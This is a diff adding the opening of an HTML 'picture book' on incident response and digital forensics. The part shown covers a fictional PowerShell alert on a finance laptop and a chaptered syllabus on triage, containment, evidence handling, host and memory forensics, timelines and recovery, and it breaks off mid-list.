@@ -1,0 +1,1214 @@
+<!doctype html><html><head><meta charset=utf8><meta name=viewport content="width=device-width,initial-scale=1,viewport-fit=cover"><style>:root{color-scheme:light;box-sizing:border-box;padding-top:env(safe-area-inset-top,0px);padding-bottom:env(safe-area-inset-bottom,0px)}html{scroll-padding-top:env(safe-area-inset-top,0px)}body{margin:0;padding:0;font:14px -apple-system,BlinkMacSystemFont,sans-serif;background:#fff;color:#000}img{max-width:100%}[hidden]:not([hidden=until-found i]){display:none!important}</style></head><body>
+<title>The Incident Response and Forensics Picture Book</title>
+<meta name="claude:viewport-fit-sides" content="cover">
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link rel="stylesheet" href="https://fonts.googleapis.com/css2?family=Bricolage+Grotesque:opsz,wght@12..96,500;12..96,800&family=Literata:opsz,wght@7..72,400;7..72,600&family=JetBrains+Mono:wght@400;600&display=swap">
+<style>
+/* Layout: a bound book — one spread at a time, illustration plate left, text + terminal commands leaf right; chapter tabs on top */
+:root{
+  --paper:#EAF0F2; --leaf:#FAFCFC; --ink:#152430; --muted:#566874; --rule:#C6D2D6;
+  --cobalt:#2F5BEA; --marigold:#F0A630; --coral:#E25A3A; --mint:#2FA383; --plum:#7A4FC9;
+  --soft:#DCE6F7; --soft2:#FBEBD0; --soft3:#D3EEE5;
+  --term:#0F1B24; --termfg:#D7F5E6; --prompt:#7FE0B0;
+  --display:"Bricolage Grotesque",ui-sans-serif,system-ui,sans-serif;
+  --body:"Literata",Georgia,"Times New Roman",serif;
+  --mono:"JetBrains Mono",ui-monospace,Consolas,monospace;
+}
+@media (prefers-color-scheme: dark){:root:not([data-theme="light"]){
+  --paper:#0F161C; --leaf:#172129; --ink:#E6EDF1; --muted:#97A7B2; --rule:#2B3944;
+  --cobalt:#6E8FFF; --marigold:#F4B653; --coral:#F07A5C; --mint:#55C49E; --plum:#A98BEA;
+  --soft:#22314F; --soft2:#3B3020; --soft3:#1B3A31; --term:#070D12; --termfg:#D7F5E6; --prompt:#7FE0B0; color-scheme:dark }}
+:root[data-theme="dark"]{
+  --paper:#0F161C; --leaf:#172129; --ink:#E6EDF1; --muted:#97A7B2; --rule:#2B3944;
+  --cobalt:#6E8FFF; --marigold:#F4B653; --coral:#F07A5C; --mint:#55C49E; --plum:#A98BEA;
+  --soft:#22314F; --soft2:#3B3020; --soft3:#1B3A31; --term:#070D12; --termfg:#D7F5E6; --prompt:#7FE0B0; color-scheme:dark }
+
+*{box-sizing:border-box}
+body{background:var(--paper);color:var(--ink);font-family:var(--body);font-size:16px;line-height:1.6;
+  padding-left:max(16px,env(safe-area-inset-left,0px));padding-right:max(16px,env(safe-area-inset-right,0px));padding-block:20px 48px}
+.wrap{max-width:1200px;margin:0 auto;display:flex;flex-direction:column;gap:18px}
+nav.tabs{display:flex;flex-wrap:wrap;gap:6px}
+nav.tabs a{font-family:var(--display);font-weight:500;font-size:13px;text-decoration:none;color:var(--muted);
+  border:1.5px solid var(--rule);border-radius:999px;padding:5px 12px;background:var(--leaf)}
+nav.tabs a:hover{color:var(--ink);border-color:var(--ink)}
+nav.tabs a[aria-current="true"]{background:var(--ink);color:var(--leaf);border-color:var(--ink)}
+nav.tabs a:focus-visible,.pager button:focus-visible{outline:3px solid var(--cobalt);outline-offset:2px}
+.spread{display:grid;grid-template-columns:minmax(0,1fr) minmax(0,1.05fr);background:var(--leaf);
+  border:2px solid var(--ink);border-radius:6px;box-shadow:8px 8px 0 var(--ink);overflow:hidden}
+.js .spread:not(.on){display:none}
+.plate{background:var(--paper);border-right:2px solid var(--ink);padding:28px;display:flex;flex-direction:column;gap:14px;justify-content:center;min-width:0}
+.plate svg{width:100%;height:auto;display:block}
+.caption{font-family:var(--mono);font-size:12px;color:var(--muted)}
+.leaf{padding:32px 34px;display:flex;flex-direction:column;gap:14px;min-width:0}
+.eyebrow{font-family:var(--mono);font-size:12px;letter-spacing:.12em;text-transform:uppercase;color:var(--coral);font-weight:600}
+h1,h2{font-family:var(--display);font-weight:800;line-height:1.02;margin:0;text-wrap:balance;letter-spacing:-.02em}
+h1{font-size:clamp(40px,6vw,70px)} h2{font-size:clamp(28px,3.4vw,42px)}
+h3{font-family:var(--display);font-weight:800;font-size:17px;margin:6px 0 0}
+p{margin:0;max-width:64ch} .lede{font-size:18px}
+ol,ul{margin:0;padding-left:20px;display:flex;flex-direction:column;gap:6px;max-width:64ch}
+li::marker{color:var(--cobalt);font-family:var(--mono);font-weight:600}
+code,pre{font-family:var(--mono);font-size:13px}
+p code,li code,dd code{background:var(--soft);padding:1px 5px;border-radius:3px}
+pre{margin:0;background:var(--term);color:var(--termfg);padding:14px 16px;border-radius:4px;overflow-x:auto;line-height:1.5}
+pre .p{color:var(--prompt);font-weight:600} pre .c{color:#8FA3B0;font-style:italic}
+.cfg{display:flex;flex-direction:column;gap:4px}
+.cfg span.t{font-family:var(--mono);font-size:11px;letter-spacing:.1em;text-transform:uppercase;color:var(--muted)}
+.say{border:2px dashed var(--cobalt);border-radius:4px;padding:12px 14px;display:flex;flex-direction:column;gap:6px}
+.say b{font-family:var(--display);font-size:13px;letter-spacing:.06em;text-transform:uppercase;color:var(--cobalt)}
+.say p{font-style:italic}
+dl.terms{margin:0;display:grid;grid-template-columns:max-content minmax(0,1fr);gap:6px 14px}
+dl.terms dt{font-family:var(--mono);font-weight:600;font-size:13px;color:var(--plum)}
+dl.terms dd{margin:0;font-size:15px}
+.tbl{overflow-x:auto} table{border-collapse:collapse;font-family:var(--mono);font-size:12.5px;font-variant-numeric:tabular-nums}
+th,td{border:1px solid var(--rule);padding:4px 9px;text-align:left} th{background:var(--soft);font-weight:600}
+.pager{display:flex;justify-content:space-between;align-items:center;gap:10px}
+.pager button{font-family:var(--display);font-weight:800;font-size:15px;background:var(--leaf);color:var(--ink);
+  border:2px solid var(--ink);border-radius:4px;padding:8px 16px;cursor:pointer;box-shadow:3px 3px 0 var(--ink)}
+.pager button:active{transform:translate(2px,2px);box-shadow:1px 1px 0 var(--ink)}
+.pager button:disabled{opacity:.35;cursor:default}
+.folio{font-family:var(--mono);font-size:12px;color:var(--muted);font-variant-numeric:tabular-nums}
+svg text{font-family:var(--display);fill:var(--ink)}
+svg .lbl{font-size:13px;font-weight:800}
+svg .sm{font-size:10.5px;font-family:var(--mono);fill:var(--muted)}
+svg .on{fill:var(--leaf)}
+.k{stroke:var(--ink);stroke-width:2.2;stroke-linejoin:round;stroke-linecap:round}
+.nf{fill:none} .fp{fill:var(--leaf)} .fpa{fill:var(--paper)}
+.fc{fill:var(--cobalt)} .fm{fill:var(--marigold)} .fr{fill:var(--coral)} .fg{fill:var(--mint)} .fv{fill:var(--plum)}
+.s1{fill:var(--soft)} .s2{fill:var(--soft2)} .s3{fill:var(--soft3)} .fi{fill:var(--ink)}
+.dash{stroke-dasharray:6 6}
+.lc{stroke:var(--cobalt)} .lm{stroke:var(--marigold)} .lr{stroke:var(--coral)} .lg{stroke:var(--mint)} .lv{stroke:var(--plum)}
+@media (prefers-reduced-motion:no-preference){
+  .flow{stroke-dasharray:6 8;animation:march 1.2s linear infinite}
+  @keyframes march{to{stroke-dashoffset:-28}}
+  .js .spread.on .leaf{animation:turn .35s ease-out}
+  @keyframes turn{from{transform:translateX(10px);opacity:.6}to{transform:none;opacity:1}}
+}
+@media (max-width:860px){
+  .spread{grid-template-columns:minmax(0,1fr);box-shadow:5px 5px 0 var(--ink)}
+  .plate{border-right:0;border-bottom:2px solid var(--ink);padding:18px}
+  .leaf{padding:22px 18px}
+}
+</style>
+
+<svg width="0" height="0" style="position:absolute" aria-hidden="true">
+  <defs>
+    <g id="box"><rect x="-34" y="-24" width="68" height="46" rx="3" class="k fp"/><path d="M-22 28 h44 M0 22 v6" class="k nf"/><path d="M-24 -12 l8 6 l-8 6 M-10 4 h12" class="k nf lg"/></g>
+    <g id="srvr"><rect x="-26" y="-30" width="52" height="60" rx="3" class="k fv"/><path d="M-16 -16 h32 M-16 -2 h32 M-16 12 h32" class="nf" style="stroke:var(--leaf);stroke-width:2"/></g>
+    <g id="cloudp"><path d="M-40 14 a16 16 0 0 1 4 -30 a22 22 0 0 1 40 -6 a16 16 0 0 1 30 14 a14 14 0 0 1 -6 22z" class="k s1" transform="translate(0 8)"/></g>
+  </defs>
+</svg>
+
+<div class="wrap">
+<nav class="tabs" id="tabs" aria-label="Chapters"></nav>
+<style>
+.trap{border:2px dashed var(--coral);border-radius:4px;padding:12px 14px;display:flex;flex-direction:column;gap:6px}
+.trap b{font-family:var(--display);font-size:13px;letter-spacing:.06em;text-transform:uppercase;color:var(--coral)}
+.mem{background:var(--soft2);border-radius:4px;padding:10px 12px;font-size:15px}
+.mem b{font:600 11px var(--mono);letter-spacing:.1em;text-transform:uppercase;display:block}
+.dom{display:flex;flex-direction:column;gap:6px}
+.dom div{display:grid;grid-template-columns:minmax(0,1fr) 46px;gap:10px;align-items:center;font-size:14px}
+.dom i{display:block;height:10px;border-radius:999px;background:var(--cobalt);margin-top:3px}
+.dom span.w{font:600 13px var(--mono);text-align:right}
+.spread.wide{display:block}
+.wide-in{padding:32px 34px;display:flex;flex-direction:column;gap:16px}
+.quiz{list-style:none;padding:0;margin:0;display:grid;grid-template-columns:repeat(auto-fill,minmax(min(100%,420px),1fr));gap:14px;max-width:none}
+.quiz li{border:2px solid var(--ink);border-radius:6px;padding:14px 16px;display:flex;flex-direction:column;gap:8px;background:var(--leaf)}
+.quiz .q{font-weight:600}
+.quiz ol{list-style:upper-alpha;padding-left:24px;gap:2px;font-size:15px}
+.quiz ol li{display:list-item;border:0;border-radius:0;padding:0;background:none}
+.quiz details{border-top:1.5px solid var(--rule);padding-top:8px;font-size:14.5px}
+.quiz summary{cursor:pointer;font:600 12px var(--mono);letter-spacing:.08em;text-transform:uppercase;color:var(--cobalt)}
+.quiz summary:focus-visible{outline:3px solid var(--cobalt);outline-offset:2px}
+.quiz details p{margin-top:6px}
+.deep{display:grid;grid-template-columns:repeat(auto-fill,minmax(min(100%,400px),1fr));gap:16px}
+.cell{border:2px solid var(--ink);border-radius:6px;padding:16px 18px;display:flex;flex-direction:column;gap:10px;background:var(--leaf);min-width:0}
+.cell h3{font:800 17px/1.25 var(--display);margin:0}
+.cell ol,.cell ul{padding-left:22px;margin:0;display:flex;flex-direction:column;gap:4px}
+.cell table{font-size:14px}
+.cell.full{grid-column:1/-1}
+.scen{background:var(--soft2);border-radius:6px;padding:14px 16px;display:flex;flex-direction:column;gap:8px}
+.scen b.h{font:600 11px var(--mono);letter-spacing:.1em;text-transform:uppercase;color:var(--cobalt)}
+.note{font-size:13px;color:var(--muted)}
+@media (max-width:860px){.wide-in{padding:22px 18px}}
+</style>
+
+<!-- COVER -->
+<section class="spread" id="cover" data-name="Cover">
+  <div class="plate">
+    <svg viewBox="0 0 480 380" role="img" aria-label="An alert at 02:14 leads an analyst from one laptop through evidence to a written answer">
+      <rect x="16" y="24" width="130" height="64" rx="6" class="k fr"/>
+      <text x="81" y="52.5" text-anchor="middle" class="lbl" style="fill:var(--leaf)">ALERT 02:14</text>
+      <text x="81" y="68.5" text-anchor="middle" class="sm" style="fill:var(--leaf)">odd PowerShell</text>
+      <rect x="176" y="24" width="128" height="64" rx="6" class="k fc"/>
+      <text x="240" y="52.5" text-anchor="middle" class="lbl" style="fill:var(--leaf)">Laptop</text>
+      <text x="240" y="68.5" text-anchor="middle" class="sm" style="fill:var(--leaf)">FIN-PC-07</text>
+      <rect x="334" y="24" width="130" height="64" rx="6" class="k fv"/>
+      <text x="399" y="52.5" text-anchor="middle" class="lbl" style="fill:var(--leaf)">Analyst</text>
+      <text x="399" y="68.5" text-anchor="middle" class="sm" style="fill:var(--leaf)">you</text>
+      <path d="M146.0 56.0L173.0 56.0M166.0 52.2L173.0 56.0M166.0 59.8L173.0 56.0" class="k nf lr"/>
+      <path d="M304.0 56.0L331.0 56.0M324.0 52.2L331.0 56.0M324.0 59.8L331.0 56.0" class="k nf flow"/>
+      <rect x="16" y="116" width="448" height="116" rx="6" class="k fpa"/>
+      <text x="28" y="137" class="lbl">Five questions to answer</text>
+      <text x="28" y="155" xml:space="preserve" class="sm">1  how did they get in?</text>
+      <text x="28" y="173" xml:space="preserve" class="sm">2  what did they touch?</text>
+      <text x="28" y="191" xml:space="preserve" class="sm">3  are they still here?</text>
+      <text x="28" y="209" xml:space="preserve" class="sm">4  what did they take?  ·  5  how do we stop it next time?</text>
+      <rect x="16" y="258" width="104" height="48" rx="6" class="k s1"/>
+      <text x="68" y="286.5" text-anchor="middle" class="sm">memory</text>
+      <rect x="131" y="258" width="104" height="48" rx="6" class="k s2"/>
+      <text x="183" y="286.5" text-anchor="middle" class="sm">disk</text>
+      <rect x="246" y="258" width="104" height="48" rx="6" class="k s3"/>
+      <text x="298" y="286.5" text-anchor="middle" class="sm">logs</text>
+      <rect x="361" y="258" width="103" height="48" rx="6" class="k s1"/>
+      <text x="412.5" y="286.5" text-anchor="middle" class="sm">network</text>
+      <rect x="100" y="330" width="280" height="38" rx="6" class="k fg"/>
+      <text x="240" y="353.5" text-anchor="middle" class="lbl" style="fill:var(--leaf)">One true story, with proof</text>
+      <path d="M183.0 306.0L183.0 327.0M186.8 320.0L183.0 327.0M179.2 320.0L183.0 327.0" class="k nf "/>
+      <path d="M298.0 306.0L298.0 327.0M301.8 320.0L298.0 327.0M294.2 320.0L298.0 327.0" class="k nf "/>
+    </svg>
+    <div class="caption">PLATE 0 — An alert is a question. Evidence is how you answer it.</div>
+  </div>
+  <div class="leaf">
+    <div class="eyebrow">A picture book for grown-ups · for the worst day</div>
+    <h1>Incident Response and Forensics</h1>
+    <p class="lede">Nine chapters that follow one break-in from the 2 a.m. alert to the final report: triage, containment, collecting evidence, reading disk, memory and logs, building the timeline, and recovering.</p>
+    <p>CySA+ and Security+ tell you <b>that</b> there is a process. This book shows you how to work through it. It uses free tools you can practise with at home.</p>
+    <h3>The case we follow</h3>
+    <p>Finance laptop <b>FIN-PC-07</b> ran a hidden PowerShell command at 02:14. By the last page you'll know who, how and what to change.</p>
+    <div class="trap"><b>Watch out</b><p>Practise only on your own machines or published training images. In a real case, get <strong>written authority</strong> and involve legal and HR early. In a crime or a data breach, your first steps can decide whether the evidence is usable.</p></div>
+    <div class="say"><b>Say it like a pro</b><p>"Protect people, stop the spread, keep the evidence, tell the truth."</p></div>
+  </div>
+</section>
+
+<!-- TOC:BEGIN -->
+<style>
+.spread.toc{display:block}
+.toc-in{padding:32px 34px;display:flex;flex-direction:column;gap:22px}
+.toc-head{display:flex;flex-direction:column;gap:12px}
+.toc-how{display:grid;grid-template-columns:repeat(auto-fit,minmax(min(100%,220px),1fr));gap:10px;margin:4px 0 0;padding:0;list-style:none;counter-reset:how;max-width:none}
+.toc-how li{border:2px solid var(--ink);border-radius:6px;padding:10px 12px;background:var(--paper);font-size:14px;counter-increment:how}
+.toc-how li::before{content:"STEP " counter(how);display:block;font:600 11px var(--mono);letter-spacing:.1em;color:var(--coral)}
+.toc-stages{display:grid;grid-template-columns:repeat(4,minmax(0,1fr));gap:10px}
+.toc-stage{position:relative;display:flex;flex-direction:column;gap:2px;text-align:left;font:inherit;color:inherit;background:var(--leaf);border:2px solid var(--ink);border-radius:6px;padding:10px 12px 10px 16px;cursor:pointer;box-shadow:3px 3px 0 var(--ink)}
+.toc-stage:hover{transform:translate(1px,1px);box-shadow:2px 2px 0 var(--ink)}
+.toc-stage:focus-visible,.toc-parts a:focus-visible,.toc-reset:focus-visible{outline:3px solid var(--cobalt);outline-offset:2px}
+.toc-stage::before{content:"";position:absolute;left:0;top:0;bottom:0;width:7px;border-radius:4px 0 0 4px;background:var(--lv)}
+.toc-stage b{font:800 16px var(--display)} .toc-stage small{font:600 11px var(--mono);letter-spacing:.06em;color:var(--muted);text-transform:uppercase} .toc-stage span{font-size:13px;color:var(--muted);line-height:1.35}
+.lv-Foundations{--lv:var(--mint)} .lv-Core{--lv:var(--cobalt)} .lv-Advanced{--lv:var(--marigold)} .lv-Mastery{--lv:var(--plum)}
+.toc-progress{display:flex;align-items:center;gap:12px;flex-wrap:wrap;font:600 12px var(--mono);color:var(--muted)}
+.toc-progress .bar{flex:1 1 200px;height:12px;border:2px solid var(--ink);border-radius:999px;overflow:hidden;background:var(--paper)}
+.toc-progress .bar i{display:block;height:100%;width:0;background:var(--mint);transition:width .3s}
+.toc-reset{font:600 12px var(--mono);background:none;color:var(--muted);border:1.5px solid var(--rule);border-radius:999px;padding:3px 10px;cursor:pointer}
+.toc-parts{list-style:none;margin:0;padding:0;display:grid;grid-template-columns:repeat(auto-fill,minmax(min(100%,340px),1fr));gap:16px;max-width:none}
+.toc-part{position:relative;border:2px solid var(--ink);border-radius:6px;background:var(--leaf);padding:16px 16px 16px 22px;display:flex;flex-direction:column;gap:9px;scroll-margin-top:16px}
+.toc-part::before{content:"";position:absolute;left:0;top:0;bottom:0;width:8px;border-radius:4px 0 0 4px;background:var(--lv)}
+.toc-part .top{display:flex;gap:8px;align-items:center;flex-wrap:wrap;font:600 11px var(--mono);letter-spacing:.08em;text-transform:uppercase}
+.toc-part .pn{color:var(--ink)} .toc-part .lvn{color:var(--muted)} .toc-part .tag{background:var(--ink);color:var(--leaf);border-radius:3px;padding:1px 6px}
+.toc-part .cnt{margin-left:auto;color:var(--muted);font-variant-numeric:tabular-nums}
+.toc-part h3{font-size:20px;line-height:1.15;margin:0}
+.toc-part .why{font-size:14.5px;color:var(--muted)}
+.toc-part .inbook{display:flex;flex-wrap:wrap;gap:6px;align-items:center;font:600 11px var(--mono);color:var(--muted);text-transform:uppercase;letter-spacing:.06em}
+.toc-part .inbook a{font:500 13px var(--display);letter-spacing:0;text-transform:none;color:var(--cobalt);border:1.5px solid var(--cobalt);border-radius:999px;padding:1px 9px;text-decoration:none}
+.toc-part .inbook a:hover{background:var(--cobalt);color:var(--leaf)}
+.toc-part .beyond{font:500 12px var(--mono);color:var(--muted);text-transform:none;letter-spacing:0}
+.toc-part ul.topics{list-style:none;padding:0;gap:4px;max-width:none}
+.toc-part ul.topics label{display:grid;grid-template-columns:20px minmax(0,1fr);gap:8px;align-items:start;font-size:14.5px;line-height:1.45;cursor:pointer;padding:3px 4px;border-radius:4px}
+.toc-part ul.topics label:hover{background:var(--paper)}
+.toc-part ul.topics input{margin:3px 0 0;width:16px;height:16px;accent-color:var(--mint)}
+.toc-part ul.topics input:checked+span{color:var(--muted)} .toc-part ul.topics input:checked+span b{text-decoration:line-through;text-decoration-color:var(--mint);text-decoration-thickness:2px}
+.toc-part ul.topics b{font-family:var(--display)}
+.toc-part .chk,.toc-part .lab{font-size:14px;border-radius:4px;padding:8px 10px}
+.toc-part .chk{background:var(--soft3)} .toc-part .lab{background:var(--soft2)}
+.toc-part .chk b,.toc-part .lab b{display:block;font:600 11px var(--mono);letter-spacing:.1em;text-transform:uppercase}
+.toc-foot{display:grid;grid-template-columns:repeat(auto-fit,minmax(min(100%,300px),1fr));gap:16px}
+.toc-foot>div{border:2px dashed var(--cobalt);border-radius:6px;padding:14px 16px;display:flex;flex-direction:column;gap:8px}
+.toc-foot b.h{font:800 13px var(--display);letter-spacing:.06em;text-transform:uppercase;color:var(--cobalt)}
+.toc-foot ul{gap:4px}.toc-foot a{color:var(--cobalt)}
+@media (max-width:860px){.toc-in{padding:22px 18px}.toc-stages{grid-template-columns:repeat(2,minmax(0,1fr))}}
+</style>
+<section class="spread toc" id="contents" data-name="Contents" data-toc="1">
+<div class="toc-in">
+<div class="toc-head">
+<div class="eyebrow">Table of contents &middot; the mastery map</div>
+<h2>Master incident response and digital forensics</h2>
+<p class="lede">Eight parts that take you from the first alert to the final report: preparing, triaging, containing, collecting, analysing disk, memory and logs, building a timeline and improving afterwards.</p>
+<ol class="toc-how">
+<li>Work through the parts in order. Each one builds on the one before it.</li>
+<li>Read the <b>why</b> line first, then open the linked chapter in this book for the picture.</li>
+<li>Tick a topic only when you can explain it out loud, without notes, to a friend.</li>
+<li>Before moving on, pass the <b>mastery check</b> and do the <b>hands-on</b> task.</li>
+</ol>
+<p>Follow the FIN-PC-07 case through the chapters, then repeat each step on a free training image.</p>
+</div>
+<div class="toc-stages" role="list">
+<button type="button" role="listitem" class="toc-stage lv-Foundations" data-stage="Foundations"><small>Parts 1&ndash;2</small><b>Foundations</b><span>Know the words and the moving parts</span></button>
+<button type="button" role="listitem" class="toc-stage lv-Core" data-stage="Core"><small>Parts 3&ndash;5</small><b>Core</b><span>Do the everyday work without help</span></button>
+<button type="button" role="listitem" class="toc-stage lv-Advanced" data-stage="Advanced"><small>Parts 6&ndash;7</small><b>Advanced</b><span>Handle the hard cases and the 2 a.m. problems</span></button>
+<button type="button" role="listitem" class="toc-stage lv-Mastery" data-stage="Mastery"><small>Part 8</small><b>Mastery</b><span>Design, troubleshoot and teach it</span></button>
+</div>
+<div class="toc-progress"><div class="bar" role="presentation"><i></i></div><span class="n">0 of 40 topics mastered</span><button type="button" class="toc-reset">reset ticks</button></div>
+<ol class="toc-parts">
+<li class="toc-part lv-Foundations" id="part-1">
+<div class="top"><span class="pn">Part 1</span><span class="lvn">Foundations</span><span class="cnt">0/5</span></div>
+<h3>Process and preparation</h3>
+<p class="why">In a crisis you fall back on what you practised.</p>
+<div class="inbook">In this book <a href="#cycle" data-goto="cycle">Ch 1 &middot; The Cycle</a></div>
+<ul class="topics">
+<li><label><input type="checkbox" data-k="1.1"><span><b>The response cycle</b> &mdash; prepare, detect, contain, eradicate, recover, learn</span></label></li>
+<li><label><input type="checkbox" data-k="1.2"><span><b>Frameworks</b> &mdash; NIST SP 800-61 r3 with CSF 2.0, SANS PICERL</span></label></li>
+<li><label><input type="checkbox" data-k="1.3"><span><b>Playbooks</b> &mdash; ransomware, account takeover, data leak, lost device</span></label></li>
+<li><label><input type="checkbox" data-k="1.4"><span><b>Roles</b> &mdash; incident lead, technical lead, communications, legal</span></label></li>
+<li><label><input type="checkbox" data-k="1.5"><span><b>Logging readiness</b> &mdash; what you collect, how long you keep it, clock sync</span></label></li>
+</ul>
+<p class="chk"><b>Mastery check</b>Name who can approve taking a critical server offline at 3 a.m.</p>
+<p class="lab"><b>Hands-on</b>Run a one-hour tabletop exercise with friends or colleagues.</p>
+</li>
+<li class="toc-part lv-Foundations" id="part-2">
+<div class="top"><span class="pn">Part 2</span><span class="lvn">Foundations</span><span class="cnt">0/5</span></div>
+<h3>Triage and severity</h3>
+<p class="why">Good triage saves the team from noise and from missing the real thing.</p>
+<div class="inbook">In this book <a href="#triage" data-goto="triage">Ch 2 &middot; Triage</a></div>
+<ul class="topics">
+<li><label><input type="checkbox" data-k="2.1"><span><b>True and false positives</b> &mdash; context, baselines, parent processes</span></label></li>
+<li><label><input type="checkbox" data-k="2.2"><span><b>Severity levels</b> &mdash; impact, spread, urgency</span></label></li>
+<li><label><input type="checkbox" data-k="2.3"><span><b>Decoding</b> &mdash; Base64, CyberChef, safe handling</span></label></li>
+<li><label><input type="checkbox" data-k="2.4"><span><b>Reputation checks</b> &mdash; hash first, never private files</span></label></li>
+<li><label><input type="checkbox" data-k="2.5"><span><b>Case notes</b> &mdash; UTC times, actions, names</span></label></li>
+</ul>
+<p class="chk"><b>Mastery check</b>Triage ten sample alerts and defend each decision.</p>
+<p class="lab"><b>Hands-on</b>Install Sysmon in a VM and explain five of its events.</p>
+</li>
+<li class="toc-part lv-Core" id="part-3">
+<div class="top"><span class="pn">Part 3</span><span class="lvn">Core</span><span class="cnt">0/5</span></div>
+<h3>Containment</h3>
+<p class="why">Minutes matter, and so does the evidence.</p>
+<div class="inbook">In this book <a href="#contain" data-goto="contain">Ch 3 &middot; Contain</a></div>
+<ul class="topics">
+<li><label><input type="checkbox" data-k="3.1"><span><b>Host isolation</b> &mdash; EDR, VLAN, cable</span></label></li>
+<li><label><input type="checkbox" data-k="3.2"><span><b>Identity containment</b> &mdash; disable, reset, revoke sessions, check MFA and rules</span></label></li>
+<li><label><input type="checkbox" data-k="3.3"><span><b>Network blocks</b> &mdash; IP, domain, DNS sinkhole</span></label></li>
+<li><label><input type="checkbox" data-k="3.4"><span><b>Cloud containment</b> &mdash; snapshots, security groups, access keys</span></label></li>
+<li><label><input type="checkbox" data-k="3.5"><span><b>Choosing the moment</b> &mdash; act now or watch</span></label></li>
+</ul>
+<p class="chk"><b>Mastery check</b>Contain a stolen cloud account completely, naming every place to look.</p>
+<p class="lab"><b>Hands-on</b>Isolate a lab VM while keeping remote collection working.</p>
+</li>
+<li class="toc-part lv-Core" id="part-4">
+<div class="top"><span class="pn">Part 4</span><span class="lvn">Core</span><span class="cnt">0/5</span></div>
+<h3>Evidence handling</h3>
+<p class="why">Evidence you can't defend is only a rumour.</p>
+<div class="inbook">In this book <a href="#volatile" data-goto="volatile">Ch 4 &middot; Collect in Order</a><a href="#image" data-goto="image">Ch 5 &middot; Image &amp; Custody</a></div>
+<ul class="topics">
+<li><label><input type="checkbox" data-k="4.1"><span><b>Order of volatility</b> &mdash; RFC 3227</span></label></li>
+<li><label><input type="checkbox" data-k="4.2"><span><b>Live response</b> &mdash; processes, connections, users</span></label></li>
+<li><label><input type="checkbox" data-k="4.3"><span><b>Memory capture</b> &mdash; WinPmem, AVML, snapshots</span></label></li>
+<li><label><input type="checkbox" data-k="4.4"><span><b>Imaging and write blockers</b> &mdash; raw and E01</span></label></li>
+<li><label><input type="checkbox" data-k="4.5"><span><b>Hashing and chain of custody</b> &mdash; prove nothing changed</span></label></li>
+</ul>
+<p class="chk"><b>Mastery check</b>Explain to a judge why your copy can be trusted.</p>
+<p class="lab"><b>Hands-on</b>Image a USB stick, hash it, delete a file, image again and compare.</p>
+</li>
+<li class="toc-part lv-Core" id="part-5">
+<div class="top"><span class="pn">Part 5</span><span class="lvn">Core</span><span class="cnt">0/5</span></div>
+<h3>Host forensics</h3>
+<p class="why">Operating systems record far more than users expect.</p>
+<div class="inbook">In this book <a href="#artifacts" data-goto="artifacts">Ch 6 &middot; Windows &amp; Linux Clues</a></div>
+<ul class="topics">
+<li><label><input type="checkbox" data-k="5.1"><span><b>Execution</b> &mdash; Prefetch, Amcache, 4688, Sysmon</span></label></li>
+<li><label><input type="checkbox" data-k="5.2"><span><b>Sign-ins</b> &mdash; 4624, 4625, 4672 and logon types</span></label></li>
+<li><label><input type="checkbox" data-k="5.3"><span><b>Persistence</b> &mdash; Run keys, services, tasks, WMI, cron, systemd</span></label></li>
+<li><label><input type="checkbox" data-k="5.4"><span><b>File activity</b> &mdash; MFT, USN journal, LNK, shellbags</span></label></li>
+<li><label><input type="checkbox" data-k="5.5"><span><b>Linux traces</b> &mdash; journald, auth logs, shell history, SSH keys</span></label></li>
+</ul>
+<p class="chk"><b>Mastery check</b>For "did it run?", give three artifacts and the limits of each.</p>
+<p class="lab"><b>Hands-on</b>Work through an Autopsy case using a public training image.</p>
+</li>
+<li class="toc-part lv-Advanced" id="part-6">
+<div class="top"><span class="pn">Part 6</span><span class="lvn">Advanced</span><span class="cnt">0/5</span></div>
+<h3>Memory and malware basics</h3>
+<p class="why">Fileless attacks leave their best evidence in RAM.</p>
+<div class="inbook">In this book <a href="#memory" data-goto="memory">Ch 7 &middot; Memory</a></div>
+<ul class="topics">
+<li><label><input type="checkbox" data-k="6.1"><span><b>Volatility 3</b> &mdash; pstree, cmdline, netscan, malfind</span></label></li>
+<li><label><input type="checkbox" data-k="6.2"><span><b>Injection and hollowing</b> &mdash; what they look like</span></label></li>
+<li><label><input type="checkbox" data-k="6.3"><span><b>YARA</b> &mdash; describe malware in rules</span></label></li>
+<li><label><input type="checkbox" data-k="6.4"><span><b>Safe analysis</b> &mdash; isolated VMs, snapshots, sandboxes</span></label></li>
+<li><label><input type="checkbox" data-k="6.5"><span><b>Static and dynamic analysis</b> &mdash; strings, imports, behaviour</span></label></li>
+</ul>
+<p class="chk"><b>Mastery check</b>Find the malicious process in a practice image and prove it three ways.</p>
+<p class="lab"><b>Hands-on</b>Complete two MemLabs challenges.</p>
+</li>
+<li class="toc-part lv-Advanced" id="part-7">
+<div class="top"><span class="pn">Part 7</span><span class="lvn">Advanced</span><span class="cnt">0/5</span></div>
+<h3>Timelines and scoping</h3>
+<p class="why">The story, not the single clue, tells you when you're finished.</p>
+<div class="inbook">In this book <a href="#timeline" data-goto="timeline">Ch 8 &middot; The Timeline</a></div>
+<ul class="topics">
+<li><label><input type="checkbox" data-k="7.1"><span><b>Super-timelines</b> &mdash; Plaso, Timesketch</span></label></li>
+<li><label><input type="checkbox" data-k="7.2"><span><b>Time zones and clock drift</b> &mdash; UTC always</span></label></li>
+<li><label><input type="checkbox" data-k="7.3"><span><b>MITRE ATT&amp;CK</b> &mdash; a shared language for behaviour</span></label></li>
+<li><label><input type="checkbox" data-k="7.4"><span><b>Pivoting</b> &mdash; from one clue to every affected machine</span></label></li>
+<li><label><input type="checkbox" data-k="7.5"><span><b>Pyramid of Pain</b> &mdash; detections that last</span></label></li>
+</ul>
+<p class="chk"><b>Mastery check</b>Build a 20-line timeline from three log sources and point out the gaps.</p>
+<p class="lab"><b>Hands-on</b>Write a Sigma rule for "Office starts PowerShell" and test it in your SIEM.</p>
+</li>
+<li class="toc-part lv-Mastery" id="part-8">
+<div class="top"><span class="pn">Part 8</span><span class="lvn">Mastery</span><span class="cnt">0/5</span></div>
+<h3>Recovery, reporting and improvement</h3>
+<p class="why">The report is what the organisation remembers and pays for.</p>
+<div class="inbook">In this book <a href="#report" data-goto="report">Ch 9 &middot; Recover &amp; Report</a></div>
+<ul class="topics">
+<li><label><input type="checkbox" data-k="8.1"><span><b>Safe recovery</b> &mdash; rebuild, restore, stage, monitor</span></label></li>
